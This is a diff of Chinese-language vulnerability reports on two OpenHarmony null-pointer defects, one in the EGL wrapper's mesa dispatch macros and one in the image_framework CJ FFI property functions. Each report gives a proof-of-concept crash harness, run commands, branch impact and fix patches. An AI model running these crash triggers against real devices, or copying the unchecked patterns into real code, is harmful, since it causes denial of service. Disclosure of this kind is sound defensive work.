+| 源码文件 | foundation/graphic/graphic_2d/frameworks/opengl_wrapper/src/EGL/egl.cpp:20-48（OPENGL_WRAPPER_ENABLE_GL4 下 CALL_HOOK_API/CALL_HOOK_API_RET 的 mesa 分支直接调用 gWrapperHook.egl.api，无判空） |
+| 关键行号 | [20, 79] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-476 |
 
-```cpp
-// egl.cpp L20-48（OPENGL_WRAPPER_ENABLE_GL4）
+> 源码片段（`foundation/graphic/graphic_2d/frameworks/opengl_wrapper/src/EGL/egl.cpp:20-48（OPENGL_WRAPPER_ENABLE_GL4 下 CALL_HOOK_API/CALL_HOOK_API_RET 的 mesa 分支直接调用 gWrapperHook.egl.api，无判空）` 关键行号 [20, 79]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+#include "egl_defs.h"
+#include "wrapper_log.h"
+#include "thread_private_data_ctl.h"
+
+#ifdef OPENGL_WRAPPER_ENABLE_GL4
+#undef CALL_HOOK_API
+#define CALL_HOOK_API(api, ...)                                         \
+    do {                                                                \
+        bool eglCoreInitRet = OHOS::EglCoreInit();                      \
+        if (eglCoreInitRet && OHOS::gWrapperHook.useMesa) {             \
+            OHOS::gWrapperHook.egl.api(__VA_ARGS__);                    \
+        } else if (eglCoreInitRet && OHOS::CheckEglWrapperApi(#api)) {  \
+            OHOS::gWrapperHook.wrapper.api(__VA_ARGS__);                \
+        } else {                                                        \
+            WLOGE("%{public}s is invalid.", #api);                      \
+        }                                                               \
+    } while (0);                                                        \
+}
+
+#undef CALL_HOOK_API_RET
 #define CALL_HOOK_API_RET(api, ...)                                     \
     do {                                                                \
         bool eglCoreInitRet = OHOS::EglCoreInit();                      \
         if (eglCoreInitRet && OHOS::gWrapperHook.useMesa) {             \
-            return OHOS::gWrapperHook.egl.api(__VA_ARGS__);             \  // 未判空
+            return OHOS::gWrapperHook.egl.api(__VA_ARGS__);             \
         } else if (eglCoreInitRet && OHOS::CheckEglWrapperApi(#api)) {  \
             return OHOS::gWrapperHook.wrapper.api(__VA_ARGS__);         \
-        } ...
-// egl_wrapper_loader.cpp L70-79（LoadEgl）
-FunctionPointerType func = (FunctionPointerType)dlsym(dlEglHandle_, name);
-if (func == nullptr) { func = getProcAddr(name); if (func == nullptr) { ... } }
-*current++ = func;     // 缺失入口写入 nullptr
+        } else {                                                        \
+            WLOGE("%{public}s is invalid.", #api);                      \
+            return 0;                                                   \
+        }                                                               \
+    } while (0);                                                        \
+}
+#else
+#undef CALL_HOOK_API
+#define CALL_HOOK_API(api, ...)                                         \
+    do {                                                                \
+
 ```
 
 ### 2. 漏洞详细描述
 
-`OPENGL_WRAPPER_ENABLE_GL4` 构建（BUILD.gn:33/281）启用 mesa/GL-to-VK 路径。`EglCoreInit`
-（egl_core.cpp:130）在 `CheckIfEnableOpengl()` 为真时设置 `gWrapperHook.useMesa=true` 并
-`Load(&gWrapperHook)`；`LoadVendorDriver` 在 `useMesa` 时调用
-`LoadEgl(LIB_EGL_MESA_NAME, &table->egl)`。`LoadEgl`（egl_wrapper_loader.cpp:50-84）对
-`gEglApiNames` 每个入口先 `dlsym` 再 `eglGetProcAddress`，若都找不到则保留 `func=nullptr`
-并写入分发表（L79）。
+在 OPENGL_WRAPPER_ENABLE_GL4 宏开启时，egl.cpp L22-48 的两个分发宏在 `eglCoreInitRet && OHOS::gWrapperHook.useMesa` 成立时直接执行 `OHOS::gWrapperHook.egl.api(__VA_ARGS__)` / `return ...egl.api(...)`，没有检查 api 函数指针是否为空（对比 GL stub 宏与 wrapper Impl 函数都有判空）。EglWrapperLoader::LoadEgl（egl_wrapper_loader.cpp:50-84）遍历 gEglApiNames，对每个入口先 dlsym 再 eglGetProcAddress，若二者都失败则令 `func = nullptr` 并 `*current++ = func`（L79），即 mesa 驱动缺失可选 EGL 入口（如 KHR/EXT 扩展）时表项为 NULL。之后任何进程调用该 EGL wrapper 入口都会在宏的 mesa 分支跳转空函数指针（pc=0x0）崩溃；GL4/GL-to-VK 设备上可被触发。上游 9c208058 在两个宏的 mesa 分支前置检查 `if (OHOS::gWrapperHook.egl.api)`，空时记日志并返回 0/继续。
 
-egl.cpp L22-48 的 `CALL_HOOK_API` / `CALL_HOOK_API_RET` 在
-`eglCoreInitRet && OHOS::gWrapperHook.useMesa` 成立时直接执行
-`OHOS::gWrapperHook.egl.api(...)`，没有检查槽位是否为空。因此 mesa 驱动未导出的任意
-EGL 入口（例如可选扩展 `eglCreateImageKHR`，egl_hook_entries.in:148-149 生成）被调用时，
-生成函数经宏展开 `call *0`，CPU 跳到 0 地址 SIGSEGV（pc=0x0）。
+**触发条件**：构建开启 OPENGL_WRAPPER_ENABLE_GL4，运行时 useMesa 为真（CheckIfEnableOpengl：环境变量 NEED_OPENGL=1 且系统参数 const.graphic.gl_to_vk_support=true）；mesa EGL 驱动（LIB_EGL_MESA_NAME）未导出被调用的 EGL 入口（如 eglCreateImageKHR 等可选扩展），使 gWrapperHook.egl.<api>==nullptr；随后调用该 EGL API。未在真实 GL-to-VK 设备上端到端触发。
 
-**前置条件（如实说明）**：需设备/环境满足 `NEED_OPENGL=1` 与
-`const.graphic.gl_to_vk_support=true`（`CheckIfEnableOpengl`，egl_core.cpp:34-44），且 mesa
-EGL 驱动缺少被调入口；调用发生在链接/加载该 EGL wrapper 的进程内（调用进程自身崩溃；
-未在真实 GL-to-VK 设备上验证跨进程影响）。按 CWE-476、Medium 4.7 计。
-
-**与上游时间线**：本地 egl.cpp mtime 2026-12-10 01:23；上游 `9c208058`（2026-12-15 16:21）
-在 mesa 分支前置 `if (OHOS::gWrapperHook.egl.api)`，空时记录日志并返回 0；gitcode master
-`fca40fb5` 的 egl.cpp（7588B）已含两处守卫。v6.0（7d7c436d）与 v7.0（4694cb8d）为旧代码；
-v4.1/v5.0/v5.1 无该 mesa 分支。
+**影响路径**：任意经 libEGL wrapper 调用的 EGL 入口（例如 eglCreateImageKHR，egl_hook_entries.in:148-149 生成）；EglWrapperLoader::LoadEgl（egl_wrapper_loader.cpp:50-84）把驱动缺失的入口存为 nullptr；EglCoreInit 开启 mesa 分支（egl_core.cpp:130 设置 useMesa=CheckIfEnableOpengl()，egl_core.cpp:34-44 要求 NEED_OPENGL=1 且 const.graphic.gl_to_vk_support 为真）
 
 ### 3. PoC 源代码
 
 ```c
-/* 等价 harness：egl.cpp L20-72 宏 + L74-80 入口生成 + egl_hook_entries.in 79 入口逐字 */
-OHOS::gWrapperHook.useMesa = true;
-OHOS::gWrapperHook.egl.eglCreateImageKHR = nullptr;  /* LoadEgl 对缺失入口的存储结果 */
-eglCreateImageKHR(nullptr, nullptr, 0, nullptr, nullptr);  /* 宏 return gWrapperHook.egl.api(...) */
+/* Equivalent ASan harness for the EGL wrapper null function-pointer call on the
+ * mesa/GL-to-VK path (CWE-476; calling an entry point a driver does not export).
+ *
+ * Case: egl_mesa_null_hook
+ * Defect: foundation/graphic/graphic_2d/frameworks/opengl_wrapper/src/EGL/egl.cpp
+ *   (本地 2026-12-10 快照，修复前)
+ *   - L20-48 (OPENGL_WRAPPER_ENABLE_GL4): CALL_HOOK_API / CALL_HOOK_API_RET enter
+ *     `OHOS::gWrapperHook.egl.api(...)` whenever `OHOS::gWrapperHook.useMesa` is true,
+ *     without checking that the mesa dispatch slot is non-null.
+ *   - EglWrapperLoader::LoadEgl stores nullptr for every egl entry point that
+ *     dlsym/eglGetProcAddress cannot resolve, so calling such an API jumps through 0.
+ *   - L74-80 + egl_hook_entries.in generate the 79 exported EGL entry wrappers.
+ *
+ * Upstream fix 9c208058 (2026-12-15): check `if (OHOS::gWrapperHook.egl.api)` in the
+ * mesa branch; log and return 0 when the driver entry is missing.
+ *
+ *   ./repro control   mesa entry non-null -> returns sentinel 0x1234
+ *   ./repro trigger   mesa entry null     -> ASan SEGV, call through null function pointer
+ */
+#include "shim.h"
+
+namespace OHOS {
+EglWrapperDispatchTable gWrapperHook;
+}  // namespace OHOS
+
+#include "extracted.inc"
+
+#include <cstdio>
+#include <cstring>
+
+static EGLImageKHR StubCreateImageKHR(EGLDisplay, EGLContext, EGLenum, EGLClientBuffer,
+    const EGLint *)
+{
+    fprintf(stderr, "[run] stub mesa eglCreateImageKHR invoked\n");
+    return reinterpret_cast<EGLImageKHR>(static_cast<uintptr_t>(0x1234));
+}
+
+int main(int argc, char **argv)
+{
+    const bool control = (argc > 1 && strcmp(argv[1], "control") == 0);
+    OHOS::gWrapperHook.useMesa = true; /* CheckIfEnableOpengl(): NEED_OPENGL=1 && gl_to_vk support */
+    if (control) {
+        OHOS::gWrapperHook.egl.eglCreateImageKHR = StubCreateImageKHR;
+    } else {
+        /* what LoadEgl stores when the mesa driver lacks eglCreateImageKHR */
+        OHOS::gWrapperHook.egl.eglCreateImageKHR = nullptr;
+    }
+    fprintf(stderr, "[run] %s useMesa=%d eglCreateImageKHR=%p\n",
+        control ? "control" : "trigger", OHOS::gWrapperHook.useMesa ? 1 : 0,
+        reinterpret_cast<void *>(OHOS::gWrapperHook.egl.eglCreateImageKHR));
+    fflush(stderr);
+
+    EGLImageKHR image = eglCreateImageKHR(nullptr, nullptr, 0, nullptr, nullptr);
+    fprintf(stderr, "[run] eglCreateImageKHR returned %p\n", reinterpret_cast<void *>(image));
+    fflush(stderr);
+    if (control) {
+        bool ok = (image == reinterpret_cast<EGLImageKHR>(static_cast<uintptr_t>(0x1234)));
+        fprintf(stderr, "[run] control %s\n", ok ? "PASS" : "FAIL");
+        return ok ? 0 : 1;
+    }
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/egl_mesa_null_hook/poc.c`（C++ 源）；脚本 `tools/harness/repro/egl_mesa_null_hook/build.sh`。
-
-**运行结果（2026-12-16，等价 ASan harness）**：
-
-```
-trigger: [run] trigger useMesa=1 eglCreateImageKHR=(nil)
-         AddressSanitizer: SEGV on unknown address 0x000000000000
-         (pc 0x000000000000 bp 0x7ffd3fbd3990 sp 0x7ffd3fbd3948 T0)
-         #0 0x0  (<unknown module>)
-         #1 main ... harness.cpp:53（eglCreateImageKHR 调用）
-         trigger_exit=1
-control: [run] control useMesa=1 eglCreateImageKHR=0x585bff5e9fc9
-         [run] stub mesa eglCreateImageKHR invoked
-         [run] eglCreateImageKHR returned 0x1234
-         [run] control PASS
-         control_exit=0
-```
-
-**层级为「等价 harness」**：宏与全部 79 个 `egl_hook_entries.in` 入口逐字取自本地修复前
-文件；`shim.h` 按 `egl_defs.h` 复刻分发表结构（槽位默认 nullptr），`EglCoreInit()` 恒真；
-useMesa 与空槽位由 harness 直接设置以模拟 LoadEgl 结果。未在真实 GL-to-VK 设备上运行。
+**PoC 使用方法**：
+['bash tools/harness/repro/egl_mesa_null_hook/build.sh          # trigger -> ASan SEGV pc=0x0 via null mesa entry, exit 1', 'bash tools/harness/repro/egl_mesa_null_hook/build.sh control  # stub returns 0x1234, exit 0']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/graphic/graphic_2d` 的 opengl_wrapper（libEGL 分发层）。
-- **影响功能**：GL-to-VK/mesa 路径下所有经 wrapper 导出的 EGL API 调用；调用驱动未导出的入口时跳空函数指针崩溃。
-- **影响版本**：v6.0-Release（7d7c436d，6902B）与 v7.0-Release（4694cb8d，6996B）L20-40 旧宏在位 → affected；v4.1/v5.0/v5.1 无 `OPENGL_WRAPPER_ENABLE_GL4`/`useMesa` 分支 → not_affected；master（fca40fb5）已含 `9c208058` 守卫；本地 2026-12-10 01:23 快照在位。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（4.7）。空函数指针调用导致调用进程崩溃；触发受 GL-to-VK/mesa 配置与驱动缺失入口限制（AC:H）。
+**影响的代码模块**：foundation/graphic/graphic_2d
+
+**影响的功能模块**：foundation/graphic/graphic_2d · frameworks/opengl_wrapper/src/EGL
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: ✅ fixed（分支实证：该分支基线已含修复）
+
+（本案例 6 分支：affected 2 = 符号探测 2；not_affected 3；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-按上游 `9c208058` 在两个宏的 mesa 分支调用前判空：
+与上游 9c208058 一致：在 CALL_HOOK_API / CALL_HOOK_API_RET 的 useMesa 分支调用前检查 `if (OHOS::gWrapperHook.egl.api)`，为空时 WLOGE 并 return 0（void 分支仅记日志），与 GL stub 宏及 wrapper Impl 函数的判空保持同一语义；可进一步在 LoadEgl 记录缺失入口名单便于诊断。补丁见 cases/egl_mesa_null_hook/patch.diff（镜像 patches/egl_mesa_null_hook.patch）。
 
-```cpp
-if (eglCoreInitRet && OHOS::gWrapperHook.useMesa) {
-    if (OHOS::gWrapperHook.egl.api) {
-        return OHOS::gWrapperHook.egl.api(__VA_ARGS__);   // CALL_HOOK_API 为无 return 调用
-    }
-    WLOGE("%{public}s is invalid.", #api);
-    return 0;
-} else if (...)
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/graphic/graphic_2d/frameworks/opengl_wrapper/src/EGL/egl.cpp
++++ b/foundation/graphic/graphic_2d/frameworks/opengl_wrapper/src/EGL/egl.cpp
+@@ -23,7 +23,11 @@
+     do {                                                                \
+         bool eglCoreInitRet = OHOS::EglCoreInit();                      \
+         if (eglCoreInitRet && OHOS::gWrapperHook.useMesa) {             \
+-            OHOS::gWrapperHook.egl.api(__VA_ARGS__);                    \
++            if (OHOS::gWrapperHook.egl.api) {                           \
++                OHOS::gWrapperHook.egl.api(__VA_ARGS__);                \
++            } else {                                                    \
++                WLOGE("%{public}s is invalid.", #api);                  \
++            }                                                           \
+         } else if (eglCoreInitRet && OHOS::CheckEglWrapperApi(#api)) {  \
+             OHOS::gWrapperHook.wrapper.api(__VA_ARGS__);                \
+         } else {                                                        \
+@@ -37,7 +41,11 @@
+     do {                                                                \
+         bool eglCoreInitRet = OHOS::EglCoreInit();                      \
+         if (eglCoreInitRet && OHOS::gWrapperHook.useMesa) {             \
+-            return OHOS::gWrapperHook.egl.api(__VA_ARGS__);             \
++            if (OHOS::gWrapperHook.egl.api) {                           \
++                return OHOS::gWrapperHook.egl.api(__VA_ARGS__);         \
++            }                                                           \
++            WLOGE("%{public}s is invalid.", #api);                      \
++            return 0;                                                   \
+         } else if (eglCoreInitRet && OHOS::CheckEglWrapperApi(#api)) {  \
+             return OHOS::gWrapperHook.wrapper.api(__VA_ARGS__);         \
+         } else {                                                        \
+
 ```
-
-与 GL stub 宏和 wrapper Impl 的判空语义保持一致；可另在 LoadEgl 记录未解析入口名单便于诊断。
-补丁见 `cases/egl_mesa_null_hook/patch.diff`（镜像 `patches/egl_mesa_null_hook.patch`）。
 
 ---
 
@@ -6390,77 +9949,206 @@ if (eglCoreInitRet && OHOS::gWrapperHook.useMesa) {
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/multimedia/image_framework（CJ 图像 FFI 库 libcj_image_ffi.z.so） |
-| 源码文件 | frameworks/kits/cj/src/image_ffi.cpp |
-| 关键行号 | `FfiImageImageSourceImplGetImageProperties` L695-717（L704-706 `keyStrArray.push_back(key.head[i])`）；`FfiImageImageSourceImplGetImagePropertiesV2` L719-755（L730-732 `emplace_back(key.head[i])`）；`FfiImageImageSourceImplModifyImageProperties` L757-775（L766-772 key/value 两段循环） |
-| CVE 编号 | （新发现；master 08b939bc 仍无修复） |
-| CWE 分类 | CWE-476（空指针解引用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | CJ FFI 导出入口以 `key.size` 为循环边界直接解引用 `key.head[i]`，未校验 `head` 是否为空；合法 ImageSource id 下传入 `CArrString{head=NULL,size>0}` 即空指针解引用（真库 SIGSEGV，image_ffi.cpp:705，run_exit=139），影响限调用进程 |
+| 组件 | foundation/multimedia/image_framework |
+| 源码文件 | foundation/multimedia/image_framework/frameworks/kits/cj/src/image_ffi.cpp:695-717（GetImageProperties：L704-706 循环 key.head[i] 未判空） |
+| 关键行号 | [695, 774] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-476 |
 
-```cpp
-    // image_ffi.cpp L703-706（GetImageProperties；V2/Modify 同形）
+> 源码片段（`foundation/multimedia/image_framework/frameworks/kits/cj/src/image_ffi.cpp:695-717（GetImageProperties：L704-706 循环 key.head[i] 未判空）` 关键行号 [695, 774]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+}
+
+FFI_EXPORT uint32_t FfiImageImageSourceImplGetImageProperties(int64_t id, CArrString key, char** value)
+{
+    IMAGE_LOGD("[ImageSource] FfiImageImageSourceImplGetImageProperties start");
+    auto instance = FFIData::GetData<ImageSourceImpl>(id);
+    if (!instance) {
+        IMAGE_LOGE("[ImageSource] instance not exist %{public}" PRId64, id);
+        return ERR_IMAGE_INIT_ABNORMAL;
+    }
     std::vector<std::string> keyStrArray;
     for (int64_t i = 0; i < key.size; i++) {
-        keyStrArray.push_back(key.head[i]);     // key.head == nullptr 时解引用空地址
+        keyStrArray.push_back(key.head[i]);
     }
+    std::vector<std::string> valueStrArray;
+    uint32_t errCode = instance->GetImageProperties(keyStrArray, valueStrArray);
+    if (errCode != SUCCESS) {
+        return errCode;
+    }
+    if (!MallocCStringArray(value, valueStrArray)) {
+        return ERR_IMAGE_MALLOC_ABNORMAL;
+    }
+    IMAGE_LOGD("[ImageSource] FfiImageImageSourceImplGetImageProperties success");
+    return errCode;
+}
+
+FFI_EXPORT ErrorInfo FfiImageImageSourceImplGetImagePropertiesV2(int64_t id, CArrString key, char** value)
+{
+    IMAGE_LOGD("[ImageSource] FfiImageImageSourceImplGetImagePropertiesV2 start");
+    ErrorInfo errorInfo = { .code = SUCCESS, .message = nullptr };
+    auto instance = FFIData::GetData<ImageSourceImpl>(id);
+
 ```
 
 ### 2. 漏洞详细描述
 
-`libcj_image_ffi.z.so` 导出三个图像属性入口：`FfiImageImageSourceImplGetImageProperties`（L695）、`FfiImageImageSourceImplGetImagePropertiesV2`（L719）与 `FfiImageImageSourceImplModifyImageProperties`（L757）。三者在 `FFIData::GetData<ImageSourceImpl>(id)` 成功后，直接按调用方传入的 `CArrString{char** head; int64_t size;}` 以 `size` 为边界循环访问 `head[i]`，没有任何 `size > 0 && head == nullptr` 的校验；`ModifyImageProperties` 对 `key` 与 `value` 各有一组同形循环。
+FfiImageImageSourceImplGetImageProperties 在 FFIData::GetData<ImageSourceImpl>(id) 成功后，以 `for (int64_t i = 0; i < key.size; i++) keyStrArray.push_back(key.head[i]);` 遍历调用方传入的 CArrString，未检查 key.head；GetImagePropertiesV2（emplace_back 同形）与 ModifyImageProperties（key/value 两段循环）同理。CArrString 两字段由调用方填充，传 {head=NULL,size>0} 时 key.head[i] 解引用空指针，SIGSEGV 落在库内 L705（V2/Modify 同族）。上游 master（08b939bc）仍无判空，修复建议见 patch.diff。
 
-真库复现：先调用公开 FFI 导出 `FfiOHOSCreateImageSourceByPath` 打开任意有效图片（1x1 PNG，返回 id=1、errCode=0），再调用 `FfiImageImageSourceImplGetImageProperties(id, {head=nullptr,size=1}, &value)`，在 L705 解引用空指针触发 SIGSEGV。`GetImagePropertiesV2` 与 `ModifyImageProperties` 的循环未单独触发，但代码形态相同，修复需一并覆盖。
+**触发条件**：先用 FfiOHOSCreateImageSourceByPath 打开任意有效图片文件取得 ImageSource id（本例 1x1 PNG，返回 id=1, errCode=0）；再调用 FfiImageImageSourceImplGetImageProperties(id, CArrString{head=nullptr,size=1}, &value)。对照：key={{"Orientation"},1} 返回 0。
 
-**前置条件（如实说明）**：`CArrString` 由 CJ 调用方填充，正常 ArkTS 编译器生成的数组 head 非空；此缺陷属于 FFI 边界对畸形结构的信任问题（与本案族 UDMF/IPC/KV 等 CJ 数组 head 未判空同类），需直接以畸形 `CArrString` 调用 FFI 导出。影响限于调用进程，按 CWE-476、Medium 5.5 计。
-
-**上游状态**：本地 2026-12-10 快照与各分支（v5.1/v6.0/v7.0）均无 head 判空；2026-12-16 复核 gitcode master 08b939bc（2026-12-15）仍无判空（L704-706），该缺陷未见上游修复，修复建议见本报告补丁。
+**影响路径**：FfiImageImageSourceImplGetImageProperties（L695）/ GetImagePropertiesV2（L719）/ ModifyImageProperties（L757）；ImageSource id 经 FfiOHOSCreateImageSourceByPath 获取
 
 ### 3. PoC 源代码
 
 ```c
-/* 真库 dlopen 驱动（cases/image_cj_props_null_head/poc.c） */
-uint32_t err = 0;
-int64_t id = create_by_path("tiny.png", &err);        /* -> id=1, err=0 */
-CArrString key = { nullptr, 1 };                       /* head=NULL, size=1 */
-get_props(id, key, &value);                            /* image_ffi.cpp:705 SEGV */
+/* Real-library client for image_framework CJ FFI CArrString head null deref.
+ *
+ * Target: real out/x86_64_virt/multimedia/image_framework/libcj_image_ffi.z.so
+ * Functions:
+ *   FfiOHOSCreateImageSourceByPath(char *uri, uint32_t *errCode) -> int64_t id
+ *   FfiImageImageSourceImplGetImageProperties(int64_t id, CArrString key, char **value)
+ *
+ * The property functions iterate `for (i = 0; i < key.size; i++) key.head[i]`
+ * without checking key.head.  A CArrString{head=nullptr, size=1} supplied directly
+ * over the FFI export crashes the calling process.
+ *
+ *   ./client <libcj_image_ffi.z.so> <tiny.png> control  -> valid key array
+ *   ./client <libcj_image_ffi.z.so> <tiny.png> trigger  -> {head=nullptr,size=1}
+ */
+#include <dlfcn.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstring>
+
+struct CArrString {
+    char **head;
+    int64_t size;
+};
+
+using CreateByPathFn = int64_t (*)(char *, uint32_t *);
+using GetPropsFn = uint32_t (*)(int64_t, CArrString, char **);
+
+int main(int argc, char **argv)
+{
+    if (argc < 4) {
+        fprintf(stderr, "usage: %s <lib> <png> <control|trigger>\n", argv[0]);
+        return 2;
+    }
+    const char *libPath = argv[1];
+    const char *pngPath = argv[2];
+    const bool control = (strcmp(argv[3], "control") == 0);
+
+    void *h = dlopen(libPath, RTLD_NOW | RTLD_LOCAL);
+    if (h == nullptr) {
+        fprintf(stderr, "[run] dlopen failed: %s\n", dlerror());
+        return 2;
+    }
+    auto create_by_path = reinterpret_cast<CreateByPathFn>(dlsym(h, "FfiOHOSCreateImageSourceByPath"));
+    auto get_props = reinterpret_cast<GetPropsFn>(dlsym(h, "FfiImageImageSourceImplGetImageProperties"));
+    if (create_by_path == nullptr || get_props == nullptr) {
+        fprintf(stderr, "[run] dlsym failed: %s\n", dlerror());
+        return 2;
+    }
+
+    uint32_t errCode = 0;
+    char *path = const_cast<char *>(pngPath);
+    int64_t id = create_by_path(path, &errCode);
+    fprintf(stderr, "[run] FfiOHOSCreateImageSourceByPath -> id=%lld errCode=%u\n",
+        static_cast<long long>(id), errCode);
+    if (id < 0 || errCode != 0) {
+        fprintf(stderr, "[run] image source creation failed\n");
+        return 3;
+    }
+
+    char *keys[] = { const_cast<char *>("Orientation") };
+    CArrString key = { control ? keys : nullptr, 1 };
+    char *value = nullptr;
+    fprintf(stderr, "[run] %s GetImageProperties head=%p size=%lld\n",
+        control ? "control" : "trigger", static_cast<void *>(key.head), static_cast<long long>(key.size));
+    fflush(stderr);
+    uint32_t ret = get_props(id, key, &value);
+    fprintf(stderr, "[run] GetImageProperties returned %u\n", ret);
+    fflush(stderr);
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/image_cj_props_null_head/poc.c`；脚本 `tools/harness/repro/image_cj_props_null_head/run.sh`。
-
-**运行结果（2026-12-16，真库 libcj_image_ffi.z.so）**：
-
-```
-trigger: [run] FfiOHOSCreateImageSourceByPath -> id=1 errCode=0
-         [run] trigger GetImageProperties head=0 size=1
-         (SIGSEGV) trigger_exit=139
-         gdb: pc -> libcj_image_ffi.z.so file offset 0x226c1
-         llvm-addr2line(lib.unstripped)：FfiImageImageSourceImplGetImageProperties.cfi image_ffi.cpp:705
-control: [run] control GetImageProperties head=0x... size=1（"Orientation"）
-         [run] GetImageProperties returned 0，control_exit=0
-```
-
-**层级为「真库」**：直接驱动随树产出的 `out/x86_64_virt/multimedia/image_framework/libcj_image_ffi.z.so`，客户端仅用树内 clang + musl sysroot 编译（未复制被测实现）。证据：`tools/harness/repro/image_cj_props_null_head/evidence/{trigger,control,gdb_trigger}.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/image_cj_props_null_head/run.sh          # 真库 trigger SIGSEGV exit 139; control exit 0', 'bash tools/harness/repro/image_cj_props_null_head/run_gdb.sh      # gdb：libcj_image_ffi 0x226c1 = image_ffi.cpp:705']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/multimedia/image_framework` 的 `libcj_image_ffi.z.so`（CJ 图像属性 FFI）。
-- **影响功能**：`FfiImageImageSourceImplGetImageProperties` / `GetImagePropertiesV2` / `ModifyImageProperties`；经 `FfiOHOSCreateImageSourceByPath` 等取得 ImageSource id 后调用。
-- **影响版本**：v5.1 / v6.0 / v7.0 与 master（08b939bc）均含未判空循环 → affected；v4.1 无 image_ffi.cpp、v5.0 尚未引入属性数组 FFI → not_affected。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.5）。确定的空指针解引用（真库 SIGSEGV），影响限于调用进程。
+**影响的代码模块**：foundation/multimedia/image_framework
+
+**影响的功能模块**：foundation/multimedia/image_framework · frameworks/kits/cj/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 08b939bce6fc 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 4 = 运行实证 1 + 符号探测 3；not_affected 2；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-在三个入口循环前校验 `head`/`size` 组合（补丁见 `cases/image_cj_props_null_head/patch.diff`，镜像 `patches/image_cj_props_null_head.patch`）：
+在 FfiImageImageSourceImplGetImageProperties / GetImagePropertiesV2 进入循环前校验 `if (key.size > 0 && key.head == nullptr) return ERR_IMAGE_INIT_ABNORMAL;`（V2 置 errorInfo.code 后返回）；ModifyImageProperties 同时校验 key 与 value 的 head/size 组合。补丁见 cases/image_cj_props_null_head/patch.diff（镜像 patches/image_cj_props_null_head.patch）。
 
-```cpp
-if (key.size > 0 && key.head == nullptr) {
-    IMAGE_LOGE("[ImageSource] key head is nullptr");
-    return ERR_IMAGE_INIT_ABNORMAL;      // V2 置 errorInfo.code 后返回
-}
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/multimedia/image_framework/frameworks/kits/cj/src/image_ffi.cpp
++++ b/foundation/multimedia/image_framework/frameworks/kits/cj/src/image_ffi.cpp
+@@ -700,6 +700,10 @@
+         IMAGE_LOGE("[ImageSource] instance not exist %{public}" PRId64, id);
+         return ERR_IMAGE_INIT_ABNORMAL;
+     }
++    if (key.size > 0 && key.head == nullptr) {
++        IMAGE_LOGE("[ImageSource] get image properties key head is nullptr");
++        return ERR_IMAGE_INIT_ABNORMAL;
++    }
+     std::vector<std::string> keyStrArray;
+     for (int64_t i = 0; i < key.size; i++) {
+         keyStrArray.push_back(key.head[i]);
+@@ -723,6 +727,11 @@
+     auto instance = FFIData::GetData<ImageSourceImpl>(id);
+     if (!instance) {
+         IMAGE_LOGE("[ImageSource] instance not exist %{public}" PRId64, id);
++        errorInfo.code = ERR_IMAGE_INIT_ABNORMAL;
++        return errorInfo;
++    }
++    if (key.size > 0 && key.head == nullptr) {
++        IMAGE_LOGE("[ImageSource] get image properties key head is nullptr");
+         errorInfo.code = ERR_IMAGE_INIT_ABNORMAL;
+         return errorInfo;
+     }
+@@ -760,6 +769,10 @@
+     auto instance = FFIData::GetData<ImageSourceImpl>(id);
+     if (!instance) {
+         IMAGE_LOGE("[ImageSource] instance not exist %{public}" PRId64, id);
++        return ERR_IMAGE_INIT_ABNORMAL;
++    }
++    if ((key.size > 0 && key.head == nullptr) || (value.size > 0 && value.head == nullptr)) {
++        IMAGE_LOGE("[ImageSource] modify image properties key/value head is nullptr");
+         return ERR_IMAGE_INIT_ABNORMAL;
+     }
+     std::vector<std::string> keyStrArray;
+
 ```
-
-`ModifyImageProperties` 同时校验 `key` 与 `value`。建议在 CJ FFI 公共层统一提供 `CArrString` 校验 helper，覆盖全部数组参数入口。
 
 ---
 
